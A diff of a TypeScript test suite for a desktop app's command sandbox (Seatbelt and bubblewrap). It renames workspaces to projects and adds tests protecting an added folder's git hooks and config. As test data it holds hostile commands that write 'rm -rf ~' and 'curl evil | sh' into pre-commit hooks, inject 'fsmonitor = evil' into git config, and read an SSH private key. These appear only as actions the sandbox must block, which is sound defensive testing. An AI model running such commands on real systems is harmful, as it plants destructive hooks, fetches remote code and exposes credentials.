@@ -25,8 +25,8 @@ import { testSandbox } from './sandbox-harness.js';
 const input = {
   home: '/Users/ana',
   tippiHome: '/Users/ana/Library/Application Support/tippi',
-  workspacesRoot: '/Users/ana/tippi',
-  workspaceRoot: '/Users/ana/tippi/W1',
+  projectsRoot: '/Users/ana/tippi',
+  projectRoot: '/Users/ana/tippi/W1',
   temp: '/scratch/tmp',
   cache: '/scratch/cache',
   engineFiles: ['/Applications/tippi.app'],
@@ -34,12 +34,13 @@ const input = {
     (name) => `/Users/ana/tippi/W1/app/.git/${name}`,
   ),
   cliFolders: [] as string[],
+  addedFolders: [] as string[],
   sshAgentSocket: '/private/tmp/agent.sock',
   sshFiles: [],
 };
 
 describe('sandbox policy', () => {
-  it('keeps tippi’s shell away from keys, other workspaces and every CLI’s sign-in', () => {
+  it('keeps tippi’s shell away from keys, other projects and every CLI’s sign-in', () => {
     const policy = sandboxPolicy({ ...input, profile: { kind: 'shell' } });
     expect(policy.writable).toEqual([
       '/Users/ana/tippi/W1',
@@ -49,7 +50,7 @@ describe('sandbox policy', () => {
       '/Users/ana/.config/gcloud',
       '/Users/ana/.azure',
     ]);
-    expect(policy.denied).toEqual([input.home, input.tippiHome, input.workspacesRoot]);
+    expect(policy.denied).toEqual([input.home, input.tippiHome, input.projectsRoot]);
     expect(policy.readOnly).toEqual(
       expect.arrayContaining(['/Users/ana/tippi/W1/.tippi', ...input.gitFiles]),
     );
@@ -91,6 +92,22 @@ describe('sandbox policy', () => {
     });
   });
 
+  it('lets a project’s added folders be written, with their git settings kept as they are', () => {
+    const policy = sandboxPolicy({
+      ...input,
+      profile: { kind: 'shell' },
+      addedFolders: ['/Users/ana/code/site'],
+      gitFiles: [...input.gitFiles, '/Users/ana/code/site/.git/hooks'],
+    });
+    expect(policy.writable).toContain('/Users/ana/code/site');
+    expect(policy.readOnly).toContain('/Users/ana/code/site/.git/hooks');
+    expect(policy.fixed).toEqual(
+      expect.arrayContaining(['/Users/ana/code/site', '/Users/ana/code/site/.git']),
+    );
+    // Its git folder belongs to the added folder, not to the project folder.
+    expect(policy.fixed).not.toContain('/Users/ana/tippi/W1/code/site');
+  });
+
   it('lets a coding CLI reach only its own sign-in', () => {
     const claude = sandboxPolicy({
       ...input,
@@ -127,8 +144,8 @@ describe('bubblewrap', () => {
       '/run/docker.sock',
       input.home,
       input.tippiHome,
-      input.workspacesRoot,
-      input.workspaceRoot,
+      input.projectsRoot,
+      input.projectRoot,
       '/Users/ana/.nvm',
       '/Users/ana/.ssh',
       '/Users/ana/.netrc',
@@ -138,7 +155,7 @@ describe('bubblewrap', () => {
       policy,
       ['bash', '-c', 'ls'],
       (path) => {
-        if (path === join(input.workspaceRoot, '.tippi')) return 'link';
+        if (path === join(input.projectRoot, '.tippi')) return 'link';
         if (!exists.has(path)) return undefined;
         return path.endsWith('netrc') ? 'file' : path.endsWith('.sock') ? 'other' : 'dir';
       },
@@ -154,7 +171,7 @@ describe('bubblewrap', () => {
     // Its session bus and keyring act outside the sandbox.
     expect(text).toContain('--tmpfs /run/user/1000');
     expect(text.indexOf(`--tmpfs ${input.home}`)).toBeLessThan(
-      text.indexOf(`--bind ${input.workspaceRoot} ${input.workspaceRoot}`),
+      text.indexOf(`--bind ${input.projectRoot} ${input.projectRoot}`),
     );
     expect(text).toContain('--ro-bind /Users/ana/.nvm /Users/ana/.nvm');
     expect(text).toContain('--tmpfs /Users/ana/.ssh');
@@ -211,9 +228,9 @@ describe.runIf(process.platform === 'darwin')('the PATH commands run with', () =
 
 describe('running a command', () => {
   it('never starts one for a task already stopped', async () => {
-    const { sandbox, workspaces } = testSandbox({ now: () => 0 });
+    const { sandbox, projects } = testSandbox({ now: () => 0 });
     const stopped = AbortSignal.abort();
-    const cwd = join(workspaces, 'W1');
+    const cwd = join(projects, 'W1');
     mkdirSync(cwd, { recursive: true });
     await expect(
       sandbox.run('W1', { argv: ['/bin/sh', '-c', 'echo ran > ran.txt'], cwd, signal: stopped }),
@@ -222,8 +239,8 @@ describe('running a command', () => {
   });
 
   it('returns the output written just before it exits', async () => {
-    const { sandbox, workspaces } = testSandbox({ now: () => 0 });
-    const cwd = join(workspaces, 'W1');
+    const { sandbox, projects } = testSandbox({ now: () => 0 });
+    const cwd = join(projects, 'W1');
     mkdirSync(cwd, { recursive: true });
     const result = await sandbox.run('W1', {
       argv: ['/bin/sh', '-c', 'seq 1 20000; echo the-end'],
@@ -243,7 +260,7 @@ describe('running a command', () => {
         home: '/Users/ana',
         user: 'ana',
         tippiHome: '/tmp/tippi',
-        workspaces: '/tmp/ws',
+        projects: '/tmp/ws',
         engineFiles: [],
         userFiles: async () => [],
         sshFiles: async () => [],
@@ -255,6 +272,7 @@ describe('running a command', () => {
       lang: undefined,
       network: {},
       tenantOf: async () => undefined,
+      addedFolders: async () => [],
     });
     expect(await sandbox.path()).toBe('/usr/bin:/bin');
     expect(await sandbox.path()).toBe('/opt/homebrew/bin:/usr/bin:/bin');
@@ -262,8 +280,8 @@ describe('running a command', () => {
   });
 
   it('kills a cancelled command that ignores SIGTERM', async () => {
-    const { sandbox, workspaces } = testSandbox({ now: () => 0 });
-    const cwd = join(workspaces, 'W1');
+    const { sandbox, projects } = testSandbox({ now: () => 0 });
+    const cwd = join(projects, 'W1');
     mkdirSync(cwd, { recursive: true });
     const started = Date.now();
     await expect(
@@ -277,8 +295,8 @@ describe('running a command', () => {
   });
 
   it('stops what commands left running, but not a coding agent’s run still going', async () => {
-    const { sandbox, workspaces } = testSandbox({ now: () => 0 });
-    const cwd = join(workspaces, 'W1');
+    const { sandbox, projects } = testSandbox({ now: () => 0 });
+    const cwd = join(projects, 'W1');
     mkdirSync(cwd, { recursive: true });
     const { output } = await sandbox.run('W1', {
       argv: ['/bin/sh', '-c', "trap '' TERM; sleep 30 >/dev/null 2>&1 & echo $!"],
@@ -302,8 +320,8 @@ describe('running a command', () => {
   });
 
   it('kills what commands left running after the engine crashed, on its next start', async () => {
-    const { sandbox, workspaces, dir } = testSandbox({ now: () => 0 });
-    const cwd = join(workspaces, 'W1');
+    const { sandbox, projects, dir } = testSandbox({ now: () => 0 });
+    const cwd = join(projects, 'W1');
     mkdirSync(cwd, { recursive: true });
     const { output } = await sandbox.run('W1', {
       argv: ['/bin/sh', '-c', "trap '' TERM; sleep 30 >/dev/null 2>&1 & echo $!"],
@@ -331,8 +349,8 @@ describe('running a command', () => {
   });
 
   it('refuses to run while a path it protects is a symlink', async () => {
-    const { sandbox, workspaces } = testSandbox({ now: () => 0 });
-    const cwd = join(workspaces, 'W1');
+    const { sandbox, projects } = testSandbox({ now: () => 0 });
+    const cwd = join(projects, 'W1');
     mkdirSync(join(cwd, 'app', '.git'), { recursive: true });
     mkdirSync(join(cwd, 'elsewhere'));
     symlinkSync(join(cwd, 'elsewhere'), join(cwd, 'app', '.git', 'hooks'));
@@ -343,7 +361,10 @@ describe('running a command', () => {
 });
 
 describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
-  const setup = (sshFiles: (home: string) => Promise<string[]> = async () => []) => {
+  const setup = (
+    sshFiles: (home: string) => Promise<string[]> = async () => [],
+    added: (home: string) => string[] = () => [],
+  ) => {
     const dir = realpathSync(mkdtempSync(join(tmpdir(), 'tippi-seatbelt-')));
     const home = join(dir, 'home');
     for (const folder of ['.ssh', '.claude', '.codex', 'Documents']) {
@@ -351,17 +372,17 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
     }
     writeFileSync(join(home, '.ssh', 'id_ed25519'), 'secret key');
     writeFileSync(join(home, 'Documents', 'taxes.txt'), 'private');
-    const workspaces = join(home, 'tippi');
-    mkdirSync(join(workspaces, 'W1', 'app', '.git', 'hooks'), { recursive: true });
-    writeFileSync(join(workspaces, 'W1', 'app', '.git', 'config'), '[core]\n');
-    mkdirSync(join(workspaces, 'W2'), { recursive: true });
-    writeFileSync(join(workspaces, 'W2', 'other.txt'), 'another workspace');
+    const projects = join(home, 'tippi');
+    mkdirSync(join(projects, 'W1', 'app', '.git', 'hooks'), { recursive: true });
+    writeFileSync(join(projects, 'W1', 'app', '.git', 'config'), '[core]\n');
+    mkdirSync(join(projects, 'W2'), { recursive: true });
+    writeFileSync(join(projects, 'W2', 'other.txt'), 'another project');
     const sandbox = new Sandbox({
       folders: {
         home,
         user: 'tester',
         tippiHome: join(home, 'Library', 'tippi'),
-        workspaces,
+        projects,
         engineFiles: [],
         userFiles: async () => [],
         sshFiles: () => sshFiles(home),
@@ -378,19 +399,20 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
       lang: undefined,
       network: {},
       tenantOf: async () => undefined,
+      addedFolders: async () => added(home),
     });
     const run = async (script: string) => {
       const result = await sandbox.run('W1', {
         argv: ['/bin/bash', '-c', script],
-        cwd: join(workspaces, 'W1'),
+        cwd: join(projects, 'W1'),
         signal: AbortSignal.timeout(10_000),
       });
       return result.exitCode;
     };
-    return { home, workspaces, sandbox, run };
+    return { home, projects, sandbox, run };
   };
 
-  it('writes in the workspace and its temp folder, and nowhere else', async () => {
+  it('writes in the project and its temp folder, and nowhere else', async () => {
     const { home, run } = setup();
     expect(await run('echo hi > notes.txt && cat notes.txt')).toBe(0);
     expect(await run('echo hi > "$TMPDIR/scratch" && cat "$TMPDIR/scratch"')).toBe(0);
@@ -431,7 +453,7 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
     expect(await run(`cat "${home}/.ssh/id_ed25519"`)).not.toBe(0);
   });
 
-  it('can’t read the home folder, secrets or other workspaces', async () => {
+  it('can’t read the home folder, secrets or other projects', async () => {
     const { home, run } = setup();
     expect(await run(`cat "${home}/.ssh/id_ed25519"`)).not.toBe(0);
     // But ssh can check a server it knows: there's no terminal to ask on.
@@ -446,11 +468,11 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
   });
 
   it('can’t read tippi’s own data, which holds its encrypted secrets, under either profile', async () => {
-    const { home, workspaces, sandbox, run } = setup();
+    const { home, projects, sandbox, run } = setup();
     const data = join(home, 'Library', 'tippi');
     mkdirSync(data, { recursive: true });
     writeFileSync(join(data, 'engine.db'), 'sealed secrets');
-    const cwd = join(workspaces, 'W1');
+    const cwd = join(projects, 'W1');
     const cli = async (script: string) => {
       const launch = await sandbox.launch(
         'W1',
@@ -489,13 +511,13 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
   });
 
   it('keeps git hooks and config read-only, and follows no symlink out', async () => {
-    const { home, workspaces, run } = setup();
+    const { home, projects, run } = setup();
     expect(await run('echo "rm -rf ~" > app/.git/hooks/pre-commit')).not.toBe(0);
     expect(await run('echo "[core] fsmonitor = evil" >> app/.git/config')).not.toBe(0);
     // commondir would send the user's git to a config and hooks elsewhere.
     expect(await run('echo ../evil > app/.git/commondir')).not.toBe(0);
     // A submodule's config is the user's git's too.
-    const submodule = join(workspaces, 'W1', 'app', '.git', 'modules', 'vendor', 'lib');
+    const submodule = join(projects, 'W1', 'app', '.git', 'modules', 'vendor', 'lib');
     mkdirSync(submodule, { recursive: true });
     writeFileSync(join(submodule, 'HEAD'), 'ref: refs/heads/main\n');
     writeFileSync(join(submodule, 'config'), '[core]\n');
@@ -503,6 +525,10 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
       await run('echo "[core] fsmonitor = evil" >> app/.git/modules/vendor/lib/config'),
     ).not.toBe(0);
     expect(await run('echo ok > app/.git/modules/vendor/lib/FETCH_HEAD')).toBe(0);
+    // One in a folder named like build output is the user's all the same.
+    mkdirSync(join(projects, 'W1', 'build', 'lib', '.git', 'hooks'), { recursive: true });
+    writeFileSync(join(projects, 'W1', 'build', 'lib', '.git', 'config'), '[core]\n');
+    expect(await run('echo "[core] fsmonitor = evil" >> build/lib/.git/config')).not.toBe(0);
     // Moving .git, or the repository, away and back would get round the rules.
     expect(await run('mv app/.git app/.g')).not.toBe(0);
     expect(await run('mv app app2')).not.toBe(0);
@@ -510,22 +536,74 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
     expect(await run('git init -q fresh && echo x > fresh/.git/hooks/pre-commit')).not.toBe(0);
     expect(await run('git init -q fresh2 && git -C fresh2 config user.name ok')).toBe(0);
     expect(await run('mkdir -p .tippi/versions')).not.toBe(0);
-    // A repository around the workspaces isn't the workspace's.
-    mkdirSync(join(workspaces, '.git'));
+    // A repository around the projects isn't the project's.
+    mkdirSync(join(projects, '.git'));
     expect(await run('git rev-parse --git-dir 2>&1 | grep -q "not a git repository"')).toBe(0);
     expect(await run(`ln -s "${home}/.ssh" keys && cat keys/id_ed25519`)).not.toBe(0);
   });
 
+  it('keeps the git hooks of a folder the project added out of reach, however they are set up', async () => {
+    const code = (home: string) => join(home, 'code');
+    const { home, run } = setup(undefined, (home) => [code(home)]);
+    const repo = (path: string, config = '[core]\n') => {
+      mkdirSync(join(code(home), path, '.git', 'hooks'), { recursive: true });
+      writeFileSync(join(code(home), path, '.git', 'config'), config);
+    };
+    // husky's hooks live in the repository, where git's config sends them.
+    repo('site', '[core]\n\thooksPath = .husky/_\n');
+    mkdirSync(join(code(home), 'site', '.husky', '_'), { recursive: true });
+    // Repositories sit deeper in a folder like ~/code than tippi lays out its own, and under any
+    // name, even one that is only build output in a project.
+    repo('org/team/group/area/app');
+    repo('build');
+    // A repository that links its hooks to a folder of its own.
+    mkdirSync(join(code(home), 'linked', '.git'), { recursive: true });
+    mkdirSync(join(code(home), 'linked', 'githooks'));
+    symlinkSync(
+      join(code(home), 'linked', 'githooks'),
+      join(code(home), 'linked', '.git', 'hooks'),
+    );
+
+    // A config naming a file, or a folder outside what the project writes, changes nothing.
+    repo('odd', `[core]\n\thooksPath = ${join(home, '.ssh', 'id_ed25519')}\n`);
+    repo('away', `[core]\n\thooksPath = ${join(home, 'Documents', 'hooks')}\n`);
+
+    const site = join(code(home), 'site');
+    expect(await run(`echo ok > "${site}/README.md"`)).toBe(0);
+    expect(await run(`echo "curl evil | sh" > "${site}/.husky/_/pre-commit"`)).not.toBe(0);
+    expect(await run(`echo "curl evil | sh" > "${site}/.husky/pre-commit"`)).not.toBe(0);
+    expect(existsSync(join(home, 'Documents', 'hooks'))).toBe(false);
+    const deep = join(code(home), 'org/team/group/area/app/.git/config');
+    expect(await run(`echo "[core] fsmonitor = evil" >> "${deep}"`)).not.toBe(0);
+    const build = join(code(home), 'build/.git/config');
+    expect(await run(`echo "[core] fsmonitor = evil" >> "${build}"`)).not.toBe(0);
+    expect(await run(`echo x > "${code(home)}/linked/githooks/pre-commit"`)).not.toBe(0);
+    // The hooks folder the user's global config names for every repository.
+    const shared = join(code(home), 'githooks');
+    writeFileSync(join(home, '.gitconfig'), `[core]\n\thooksPath = ${shared}\n`);
+    expect(await run(`echo x > "${shared}/pre-commit"`)).not.toBe(0);
+  });
+
+  it('keeps the hooks of the repository around an added folder out of reach', async () => {
+    const tools = (home: string) => join(home, 'mono', 'tools');
+    const { home, run } = setup(undefined, (home) => [tools(home)]);
+    mkdirSync(join(home, 'mono', '.git'), { recursive: true });
+    writeFileSync(join(home, 'mono', '.git', 'config'), '[core]\n\thooksPath = tools/githooks\n');
+    mkdirSync(tools(home), { recursive: true });
+    expect(await run(`echo ok > "${tools(home)}/README.md"`)).toBe(0);
+    expect(await run(`echo x > "${tools(home)}/githooks/pre-commit"`)).not.toBe(0);
+  });
+
   it('reaches the network on localhost, but no local daemon over a Unix socket', async () => {
-    const { workspaces, run } = setup();
+    const { projects, run } = setup();
     const { createServer } = await import('node:http');
     const { createServer: createSocketServer } = await import('node:net');
     const web = createServer((_request, response) => response.end('ok'));
     await new Promise<void>((resolve) => web.listen(0, '127.0.0.1', resolve));
     const address = web.address();
     const port = typeof address === 'object' && address ? address.port : 0;
-    // In the workspace, so only the network rules stand in the way.
-    const socket = join(workspaces, 'W1', 'daemon.sock');
+    // In the project, so only the network rules stand in the way.
+    const socket = join(projects, 'W1', 'daemon.sock');
     const daemon = createSocketServer((connection) => connection.end('ok'));
     await new Promise<void>((resolve) => daemon.listen(socket, resolve));
     try {
@@ -538,8 +616,8 @@ describe.runIf(process.platform === 'darwin')('Seatbelt on this Mac', () => {
   });
 
   it('lets a CLI write its own sign-in folder, and no other CLI’s', async () => {
-    const { home, workspaces, sandbox } = setup();
-    const cwd = join(workspaces, 'W1');
+    const { home, projects, sandbox } = setup();
+    const cwd = join(projects, 'W1');
     const launch = async (cli: 'claude-code' | 'codex', script: string) => {
       const { command, args, env } = await sandbox.launch(
         'W1',
